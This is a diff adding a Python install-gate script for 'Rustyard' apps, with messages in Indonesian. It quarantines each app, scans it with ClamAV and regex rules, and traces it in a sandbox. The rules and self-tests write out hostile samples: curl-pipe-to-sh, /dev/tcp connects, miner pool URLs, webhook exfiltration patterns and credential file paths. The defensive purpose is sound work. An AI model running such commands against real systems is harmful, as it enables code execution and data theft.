@@ -1,0 +1,224 @@
+#!/usr/bin/env python3
+"""Install gate for Rustyard apps: nothing reaches the real home before it was fetched, checked and tried in quarantine.
+
+usage: uke-pindai pasang APP [--yakin]   quarantine, check, then install (--yakin accepts warnings, never a block)
+       uke-pindai periksa APP            the same checks, without installing
+       uke-pindai berkas PATH...         check files you downloaded yourself
+       uke-pindai buka                   the Rustyard window; what is installed there is checked when it closes
+       uke-pindai uji                    self-check, needs ClamAV
+
+A clean result means "nothing suspicious found". No scanner can prove that a program is harmless.
+"""
+import datetime, hashlib, json, os, re, shutil, stat, subprocess, sys, tempfile, time
+from pathlib import Path
+
+HOME = Path.home()
+MIN_AGE_DAYS, MIN_STARS, SIGNATURE_AGE_DAYS = 7, 1000, 3
+BLOCK, WARN, OK = 'TOLAK', 'AWAS', 'ok'
+# Text that has no business in an ordinary program. (severity, reason, pattern)
+RULES = [
+    (BLOCK, 'penambang kripto', rb'stratum\+(?:tcp|ssl)://|xmrig|cryptonight|minexmr'),
+    (BLOCK, 'mengambil data login browser', rb'(?:Login Data|cookies\.sqlite|logins\.json)[\s\S]{0,4000}(?:discord(?:app)?\.com/api/webhooks|api\.telegram\.org/bot)'),
+    (BLOCK, 'menanam diri di ld.so.preload', rb'/etc/ld\.so\.preload'),
+    (WARN, 'menyebut kunci SSH yang diizinkan', rb'\.ssh/authorized_keys'),
+    (WARN, 'mengirim ke webhook Discord atau bot Telegram', rb'discord(?:app)?\.com/api/webhooks/\d|api\.telegram\.org/bot\d'),
+    (WARN, 'mengunduh lalu langsung menjalankan skrip', rb'(?:curl|wget)[^\n|]{0,200}\|\s*(?:ba|z|da)?sh\b'),
+    (WARN, 'alamat jaringan gelap (.onion)', rb'\b[a-z2-7]{56}\.onion\b'),
+]
+# Reading these during a plain `--version` has no innocent explanation.
+PRIVATE = re.compile(r'/\.(?:ssh|gnupg|aws|kube|mozilla|password-store)/|/\.config/(?:google-chrome|chromium|BraveSoftware)|/etc/shadow|/kwalletd')
+SYSTEM_FILES = ('.rpm', '.deb', '.msi', '.exe', '.pkg')
+
+
+def run(args, **kw):
+    return subprocess.run([str(a) for a in args], capture_output=True, text=True, errors='replace', **kw)
+
+def digest(path):
+    h = hashlib.sha256()
+    with open(path, 'rb') as f:
+        while chunk := f.read(1 << 20): h.update(chunk)
+    return h.hexdigest()
+
+def files_in(*paths):
+    for p in map(Path, paths):
+        if p.is_file() and not p.is_symlink(): yield p
+        elif p.is_dir(): yield from (f for f in p.rglob('*') if f.is_file() and not f.is_symlink())
+
+
+# --- checks; each returns [(severity, text)]
+
+def check_origin(info, now=None):
+    """Who made it, for how long, and how fresh is this release."""
+    out = []
+    now = now or datetime.datetime.now(datetime.timezone.utc)
+    when = info.get('released_at')
+    age = (now - datetime.datetime.fromisoformat(when.replace('Z', '+00:00'))).days if when else None
+    if age is None: out.append((WARN, 'tanggal rilis tidak diketahui'))
+    elif age < MIN_AGE_DAYS: out.append((WARN, f'rilis baru {age} hari; pembajakan akun pengembang biasanya ketahuan dalam minggu pertama'))
+    if (info.get('stars') or 0) < MIN_STARS: out.append((WARN, f'proyek kecil, {info.get("stars") or 0} bintang'))
+    if info.get('new_project'): out.append((WARN, 'ditandai proyek baru oleh Rustyard'))
+    if info.get('archived'): out.append((WARN, 'proyek sudah ditinggalkan pembuatnya'))
+    if info.get('unofficial'): out.append((WARN, 'bukan paket resmi dari pembuatnya'))
+    if info.get('advisories'): out.append((BLOCK, f'{len(info["advisories"])} celah keamanan serius yang sudah diketahui'))
+    return out or [(OK, f'{info["stars"]} bintang, rilis {age} hari lalu')]
+
+def check_plan(text):
+    """What Rustyard says it is about to do."""
+    if re.search(r'^\s*Verified: ', text, re.M): out = [(OK, re.search(r'Verified: .*', text)[0].replace('Verified', 'asal berkas cocok'))]
+    else: out = [(BLOCK, 'berkasnya tidak punya checksum')]
+    name = re.search(r'Download (\S+)', text)
+    if not name: out.append((BLOCK, 'bukan unduhan siap pakai (pemasang sistem atau kompilasi sendiri)'))
+    elif name[1].lower().endswith(SYSTEM_FILES): out.append((BLOCK, f'{name[1]} butuh akses admin'))
+    return out
+
+def check_files(paths):
+    out, seen = [], set()
+    for f in files_in(*paths):
+        mode, name = f.stat().st_mode, f.name
+        if mode & (stat.S_ISUID | stat.S_ISGID): out.append((BLOCK, f'{name}: minta hak admin (setuid)'))
+        data = f.read_bytes()
+        if data[:4] == b'\x7fELF' and data[18:20] != b'\xb7\x00': out.append((BLOCK, f'{name}: bukan untuk ARM64'))
+        if data[:2] == b'MZ': out.append((WARN, f'{name}: program Windows di dalam paket Linux'))
+        if b'UPX!' in data[:4096]: out.append((WARN, f'{name}: isinya dipadatkan sehingga sulit diperiksa'))
+        for severity, reason, pattern in RULES:
+            if (name, reason) not in seen and re.search(pattern, data): seen.add((name, reason)); out.append((severity, f'{name}: {reason}'))
+    return out or [(OK, 'tidak ada pola mencurigakan')]
+
+def check_virus(paths):
+    stamps = [p.stat().st_mtime for p in Path('/var/lib/clamav').glob('daily.c*')]
+    if not stamps: return [(BLOCK, 'daftar virus belum ada; jalankan: sudo freshclam')]
+    r = run(['clamscan', '-r', '-i', '--no-summary', '--max-filesize=500M', '--max-scansize=1000M', '--alert-exceeds-max=yes', *paths])
+    if r.returncode == 1: return [(BLOCK, 'ClamAV: ' + l.rsplit(': ', 1)[-1]) for l in r.stdout.splitlines() if l.endswith('FOUND')]
+    if r.returncode: return [(BLOCK, 'ClamAV gagal memeriksa: ' + (r.stderr.strip().splitlines() or ['tanpa keterangan'])[-1])]
+    old = (time.time() - max(stamps)) / 86400
+    return [(OK, 'ClamAV: bersih')] + ([(WARN, f'daftar virus sudah {old:.0f} hari tidak diperbarui')] if old > SIGNATURE_AGE_DAYS else [])
+
+def sandbox(home, *command, network=False):
+    """A fake home, the system read-only, no session bus, no display."""
+    args = ['bwrap', '--unshare-all', '--die-with-parent', '--new-session', '--ro-bind', '/usr', '/usr', '--symlink', 'usr/lib', '/lib', '--symlink', 'usr/lib64', '/lib64', '--symlink', 'usr/bin', '/bin', '--symlink', 'usr/sbin', '/sbin',
+            '--proc', '/proc', '--dev', '/dev', '--tmpfs', '/tmp', '--bind', home, HOME, '--chdir', HOME, '--clearenv', '--setenv', 'HOME', HOME, '--setenv', 'PATH', f'{HOME}/.local/bin:/usr/bin', '--setenv', 'LANG', 'C.UTF-8', '--setenv', 'TERM', 'dumb']
+    for p in ['ld.so.cache', 'ld.so.conf', 'ld.so.conf.d', 'passwd', 'group', 'nsswitch.conf', 'ssl', 'pki', 'crypto-policies', 'alternatives'] + (['resolv.conf', 'hosts'] if network else []):
+        args += ['--ro-bind-try', Path('/etc', p).resolve(), f'/etc/{p}']
+    return args + (['--share-net'] if network else []) + ['--', *command]
+
+def check_behaviour(home, programs):
+    """Start each program once, without network, and watch what it reaches for."""
+    out = []
+    for p in programs:
+        with tempfile.TemporaryDirectory() as d:
+            log = Path(d, 'log')
+            try: run(['strace', '-f', '-qq', '-e', 'trace=openat,open,connect,execve', '-o', log, *sandbox(home, p, '--version')], timeout=20)
+            except subprocess.TimeoutExpired: pass
+            text = log.read_text(errors='replace') if log.exists() else ''
+        # only what happened after the program itself was started, not bubblewrap's own preparation
+        at = text.find(f'execve("{p}"')
+        if at < 0: out.append((WARN, f'{Path(p).name}: tidak bisa dicoba')); continue
+        text = text[at:]
+        touched = sorted({m[1] for m in re.finditer(r'open(?:at)?\((?:AT_FDCWD, )?"([^"]+)"', text) if PRIVATE.search(m[1])})
+        calls = sorted({m[1] for m in re.finditer(r'connect\(.*?sin6?_addr[^"]*"([^"]+)"', text)} - {'127.0.0.1', '::1'})
+        if touched: out.append((BLOCK, f'{Path(p).name}: membuka data pribadi ({", ".join(touched[:2])})'))
+        if calls: out.append((WARN, f'{Path(p).name}: langsung mencoba ke internet ({", ".join(calls[:2])})'))
+    return out or [(OK, 'saat dicoba tidak menyentuh data pribadi atau internet')]
+
+
+# --- the gate
+
+def rustyard(*args, home=None, network=True):
+    return run(sandbox(home, '/usr/bin/rustyard', *args, network=network) if home else ['rustyard', *args])
+
+def installed_programs(home):
+    return [f for f in files_in(Path(home, '.local')) if os.access(f, os.X_OK) and f.read_bytes()[:4] == b'\x7fELF']
+
+def report(results):
+    for severity, text in results: print(f'  {"✓" if severity == OK else "!" if severity == WARN else "✗"} {text}')
+    worst = {s for s, _ in results}
+    return BLOCK if BLOCK in worst else WARN if WARN in worst else OK
+
+def examine(app, home):
+    """Install into quarantine and check. Returns the verdict and the hashes of what was checked."""
+    info = rustyard('info', app, '--json', home=home)
+    try: info = json.loads(info.stdout)
+    except ValueError: print(f'  ✗ {app} tidak ada di katalog'); return BLOCK, {}
+    print(f'Memeriksa {info["name"]} {info.get("latest_version") or ""}')
+    plan = rustyard('install', app, home=home).stdout
+    first = report(check_origin(info) + check_plan(plan))
+    if first == BLOCK: return BLOCK, {}
+    r = rustyard('install', app, '--yes', home=home)
+    programs = installed_programs(home)
+    if r.returncode or not programs: print('  ✗ gagal diunduh ke karantina: ' + (r.stderr.strip().splitlines() or ['tidak ada program'])[-1]); return BLOCK, {}
+    tree = [Path(home, '.local')]
+    second = report(check_files(tree) + check_virus(tree) + check_behaviour(home, [str(HOME / p.relative_to(home)) for p in programs]))
+    return (first if second == OK else second), {str(p.relative_to(home)): digest(p) for p in programs}
+
+def install(app, sure, only_check=False):
+    cache = HOME / '.cache'; cache.mkdir(exist_ok=True)
+    with tempfile.TemporaryDirectory(dir=cache, prefix='uke-karantina-') as home:
+        verdict, hashes = examine(app, Path(home))
+    if verdict == BLOCK: print('DITOLAK. Tidak ada yang dipasang.'); return 2
+    if verdict == WARN and not sure and not only_check:
+        if not sys.stdin.isatty() or input('Ada peringatan. Tetap pasang? Ketik "ya": ').strip().lower() != 'ya': print('Dibatalkan.'); return 1
+    if only_check: print('Tidak ditemukan yang mencurigakan.' if verdict == OK else 'Ada peringatan, belum dipasang.'); return 0 if verdict == OK else 1
+    r = run(['rustyard', 'install', app, '--yes'])
+    # The real install downloads again: it must be exactly what was checked.
+    wrong = [p for p, h in hashes.items() if not (HOME / p).is_file() or digest(HOME / p) != h]
+    if r.returncode or wrong:
+        run(['rustyard', 'uninstall', app, '--yes'])
+        if app in names(): print(f'BAHAYA: {app} gagal dihapus. Jangan dijalankan; hapus dengan: rustyard uninstall {app}'); return 2
+        print('DITOLAK. Berkas yang terpasang berbeda dari yang diperiksa, jadi sudah dihapus lagi.' if wrong else 'Gagal dipasang: ' + r.stderr.strip()); return 2
+    print('Terpasang. Tidak ditemukan yang mencurigakan.' if verdict == OK else 'Terpasang dengan peringatan di atas.')
+    return 0
+
+def names(home=None):
+    try: return {a['id'] for a in json.loads(rustyard('list', '--json', home=home).stdout)['items']}
+    except (ValueError, KeyError, TypeError): return set()
+
+def window():
+    """The window lives in its own home, so its Install button can only fill the quarantine."""
+    home = HOME / '.local/share/uke-karantina'
+    shutil.rmtree(home / '.local', ignore_errors=True); home.mkdir(parents=True, exist_ok=True)  # programs go, the window's own settings stay
+    rt, display = os.environ['XDG_RUNTIME_DIR'], os.environ.get('WAYLAND_DISPLAY', 'wayland-0')
+    args = sandbox(home, '/usr/bin/rustyard', network=True)
+    at = args.index('--')
+    args[at:at] = ['--ro-bind', f'{rt}/{display}', f'{rt}/{display}', '--setenv', 'XDG_RUNTIME_DIR', rt, '--setenv', 'WAYLAND_DISPLAY', display, '--dev-bind-try', '/dev/dri', '/dev/dri', '--ro-bind', '/sys', '/sys', '--ro-bind-try', '/etc/fonts', '/etc/fonts']
+    subprocess.run([str(a) for a in args])
+    wanted = sorted(names(home) - names())
+    shutil.rmtree(home / '.local', ignore_errors=True)
+    if not wanted: return 0
+    print(f'Dipilih di Rustyard: {", ".join(wanted)}\n')
+    return max(install(a, False) for a in wanted)
+
+def test():
+    now = datetime.datetime(2026, 12, 21, tzinfo=datetime.timezone.utc)
+    good = dict(released_at='2026-11-01T00:00:00Z', stars=5000)
+    worst = lambda r: report(r)
+    assert worst(check_origin(good, now)) == OK
+    assert worst(check_origin(dict(good, released_at='2026-12-20T00:00:00Z'), now)) == WARN and worst(check_origin(dict(good, stars=3), now)) == WARN
+    assert worst(check_origin(dict(good, advisories=[1]), now)) == BLOCK
+    assert worst(check_plan('  Download a.tar.gz (1 MB)\n  Verified: publisher checksum\n')) == OK
+    assert worst(check_plan('  Download a.tar.gz (1 MB)\n  Unverified\n')) == BLOCK and worst(check_plan('  Download a.rpm\n  Verified: x\n')) == BLOCK and worst(check_plan('  Runs cargo\n  Verified: x')) == BLOCK
+    with tempfile.TemporaryDirectory(dir=HOME) as d:
+        d = Path(d); f = d / 'a'
+        def put(data, mode=0o755): f.write_bytes(data); f.chmod(mode); return check_files([d])
+        arm = b'\x7fELF' + b'\0' * 14 + b'\xb7\0'
+        assert worst(put(arm)) == OK and worst(put(b'\x7fELF' + b'\0' * 14 + b'\x3e\0')) == BLOCK
+        assert worst(put(arm + b'stratum+tcp://pool')) == BLOCK and worst(put(arm, 0o4755)) == BLOCK and worst(put(b'curl http://x/a | sh')) == WARN
+        # the industry's harmless test file; split so that this script is not flagged itself
+        f.write_bytes(b'X5O!P%@AP[4\\PZX54(P^)7CC)7}$' + b'EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*'); f.chmod(0o755)
+        assert worst(check_virus([d])) == BLOCK
+        f.write_text('halo'); assert worst(check_virus([d])) in (OK, WARN)
+        home = d / 'home'; (home / '.ssh').mkdir(parents=True); (home / '.ssh/id').write_text('x'); bad = home / 'jahat'
+        def behave(body): bad.write_text('#!/bin/bash\n' + body); bad.chmod(0o755); return worst(check_behaviour(home, [str(HOME / 'jahat')]))
+        assert behave('read x < ~/.ssh/id\n') == BLOCK and behave('exec 3<>/dev/tcp/192.0.2.1/80\n') == WARN and behave('echo 1.0\n') == OK
+    print('\nsemua uji lolos')
+
+def main():
+    what, rest = (sys.argv[1:2] or [''])[0], sys.argv[2:]
+    apps = [a for a in rest if not a.startswith('--')]
+    if what == 'uji': return test()
+    if what == 'buka': return window()
+    if what == 'berkas' and apps:
+        verdict = report(check_files(apps) + check_virus(apps)); print({OK: 'Tidak ditemukan yang mencurigakan.', WARN: 'Ada peringatan.', BLOCK: 'BERBAHAYA. Jangan dibuka.'}[verdict]); return {OK: 0, WARN: 1, BLOCK: 2}[verdict]
+    if what in ('pasang', 'periksa') and apps and all(re.fullmatch(r'[a-z0-9][a-z0-9._-]*', a) for a in apps): return max(install(a, '--yakin' in rest, what == 'periksa') for a in apps)
+    print(__doc__); return 64
+
+if __name__ == '__main__': sys.exit(main())
